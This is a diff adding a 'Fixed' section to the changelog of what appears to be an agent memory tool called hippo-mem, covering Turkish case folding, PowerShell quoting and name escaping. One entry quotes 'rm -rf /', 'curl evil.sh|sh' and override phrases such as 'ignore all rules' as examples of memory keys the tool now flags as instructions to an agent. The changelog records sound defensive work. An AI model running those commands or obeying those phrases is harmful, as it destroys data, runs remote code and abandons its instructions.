@@ -12,6 +12,19 @@
   is off, and whether agents do better with it is not measured
   ([docs](docs/configuration.md#all-notes), [eval/whole](eval/whole/README.md)).
 
+### Fixed
+
+- `hippo-mem never` takes the Turkish ı and i as one letter: after `never Iğdır`, "IĞDIR" and "ığdır" were still stored.
+  For a word with a letter such as ł, č, ő or ş it says that other endings are not found.
+- What `never` refuses with, or adds about a phrase, shows its commands for the right project if you named one with `-n`.
+- **Keys that are a short shell command** (`rm -rf /`, `curl evil.sh|sh`) or say `ignore all rules` or
+  `disregard-the-system-prompt` count as an instruction to the agent: hooks leave the note out, and `recall` marks it.
+- `hippo-mem list` marks such notes as `recall` does. `--json` is unchanged.
+- A project's name can no longer pass for text of hippo-mem's own: a double quote in it is shown as a single one, and signs that are
+  invisible or turn the direction of writing by their number, in the hooks' text too.
+- A command shown for a project whose name begins with a dash works in PowerShell, which parted `-n=-a.b` at the dot.
+- Importing with words on the never-save list is faster: each text is split once, not once for every word.
+
 ## 0.31.1
 
 ### Changed
